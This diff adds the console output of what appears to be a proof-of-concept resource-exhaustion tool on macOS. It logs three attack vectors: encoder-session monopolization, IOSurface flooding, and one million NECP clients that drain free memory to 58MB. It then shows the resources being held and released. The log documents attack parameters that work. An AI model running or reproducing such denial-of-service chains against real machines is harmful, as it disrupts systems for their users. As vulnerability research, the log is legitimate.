@@ -1,0 +1,85 @@
+=== Combined Resource Exhaustion Tool — M5 Air ===
+  PID: 9401  UID: 501
+
+╔══════════════════════════════════════════════╗
+║  COMBINED RESOURCE EXHAUSTION ATTACK CHAIN   ║
+╚══════════════════════════════════════════════╝
+
+--- BASELINE ---
+  [SYSTEM] free=1850MB wired=2790MB compressor=25109 pages load=2.00 procs=969
+
+=== VECTOR 3: VideoToolbox HW Encoder Monopolization ===
+  Target: 40 sessions (global limit ~32)
+  [BEFORE] free=1850MB wired=2790MB compressor=25109 pages load=2.00 procs=969
+  [AFTER] free=1798MB wired=2828MB compressor=25109 pages load=2.00 procs=970
+  [DELTA] wired=+38MB free=-52MB compressor=+0 pages load=2.00→2.00
+  [RESULT] 32 HW sessions + 8 SW fallback = 40 total
+  [DELTA] wired=+38MB free=-52MB compressor=+0 pages load=2.00→2.00
+
+=== VECTOR 2: IOSurface Object Exhaustion ===
+  Target: 5000 surfaces × 64x64 pixels
+  [BEFORE] free=1798MB wired=2828MB compressor=25109 pages load=2.00 procs=970
+  [PROGRESS] 1000 surfaces in 0.0s
+  [PROGRESS] 2000 surfaces in 0.0s
+  [PROGRESS] 3000 surfaces in 0.0s
+  [PROGRESS] 4000 surfaces in 0.0s
+  [PROGRESS] 5000 surfaces in 0.0s
+  [AFTER] free=1794MB wired=2828MB compressor=25109 pages load=2.00 procs=970
+  [DELTA] wired=+0MB free=-4MB compressor=+0 pages load=2.00→2.00
+  [RESULT] 5000 surfaces in 0.04s (126675/sec)
+  [DELTA] wired=+38MB free=-56MB compressor=+0 pages load=2.00→2.00
+
+=== VECTOR 1: NECP Client Exhaustion ===
+  Target: 500 fds × 2000 clients = 1000000 total
+  [BEFORE] free=1794MB wired=2828MB compressor=25109 pages load=2.00 procs=970
+  [PROGRESS] 50 fds, 100000 clients, 0.8s, 128062 clients/sec
+  [PROGRESS] 100 fds, 200000 clients, 1.6s, 126247 clients/sec
+  [PROGRESS] 150 fds, 300000 clients, 2.4s, 125454 clients/sec
+  [PROGRESS] 200 fds, 400000 clients, 3.2s, 124812 clients/sec
+  [PROGRESS] 250 fds, 500000 clients, 4.0s, 123776 clients/sec
+  [PROGRESS] 300 fds, 600000 clients, 4.9s, 123075 clients/sec
+  [PROGRESS] 350 fds, 700000 clients, 5.7s, 122613 clients/sec
+  [PROGRESS] 400 fds, 800000 clients, 6.5s, 122238 clients/sec
+  [PROGRESS] 450 fds, 900000 clients, 7.4s, 121895 clients/sec
+  [PROGRESS] 500 fds, 1000000 clients, 8.2s, 121573 clients/sec
+  [AFTER] free=58MB wired=4493MB compressor=25109 pages load=1.84 procs=970
+  [DELTA] wired=+1665MB free=-1736MB compressor=+0 pages load=2.00→1.84
+  [RESULT] 500 fds, 1000000 clients in 8.23s (121573 clients/sec)
+  [DELTA] wired=+1703MB free=-1792MB compressor=+0 pages load=2.00→1.84
+
+--- FINAL STATE ---
+  [FINAL] free=58MB wired=4493MB compressor=25109 pages load=1.84 procs=970
+  [DELTA] wired=+1703MB free=-1792MB compressor=+0 pages load=2.00→1.84
+
+  [*] Holding all resources. Press Ctrl-C to release and exit.
+  [*] Monitor system responsiveness — try launching apps, encoding video, etc.
+  [LIVE] free=63MB wired=4578MB compressor=25109 pages load=1.84 procs=970
+  [LIVE] free=70MB wired=4570MB compressor=25109 pages load=1.84 procs=970
+  [LIVE] free=69MB wired=4571MB compressor=25109 pages load=1.84 procs=970
+  [LIVE] free=75MB wired=4570MB compressor=25109 pages load=1.85 procs=970
+  [LIVE] free=74MB wired=4569MB compressor=25109 pages load=1.85 procs=971
+  [LIVE] free=86MB wired=4537MB compressor=25109 pages load=1.85 procs=970
+  [LIVE] free=82MB wired=4568MB compressor=25109 pages load=1.85 procs=971
+  [LIVE] free=86MB wired=4567MB compressor=25109 pages load=1.85 procs=971
+  [LIVE] free=90MB wired=4568MB compressor=25109 pages load=1.79 procs=971
+  [LIVE] free=77MB wired=4576MB compressor=25109 pages load=1.79 procs=972
+  [LIVE] free=73MB wired=4577MB compressor=25109 pages load=1.79 procs=971
+  [LIVE] free=74MB wired=4569MB compressor=25109 pages load=1.80 procs=971
+  [LIVE] free=98MB wired=4568MB compressor=25109 pages load=1.80 procs=972
+  [LIVE] free=100MB wired=4598MB compressor=25109 pages load=1.80 procs=972
+  [LIVE] free=113MB wired=4567MB compressor=25109 pages load=1.80 pro
+[!] Signal 2 — cleaning up...
+cs=971
+  [LIVE] free=108MB wired=4568MB compressor=25109 pages load=1.80 procs=971
+  [LIVE] free=115MB wired=4567MB compressor=25109 pages load=1.90 procs=971
+  [LIVE] free=113MB wired=4568MB compressor=25109 pages load=1.90 procs=971
+  [LIVE] free=116MB wired=4566MB compressor=25109 pages load=1.90 procs=970
+
+--- CLEANUP ---
+  [CLEANUP] Released 40 encoder sessions
+  [CLEANUP] Released 5000 IOSurfaces
+  [CLEANUP] Closed 500 NECP fds
+
+--- POST-CLEANUP ---
+  [RECOVERED] free=152MB wired=4534MB compressor=25109 pages load=1.90 procs=971
+  [DELTA] wired=+1744MB free=-1698MB compressor=+0 pages load=2.00→1.90
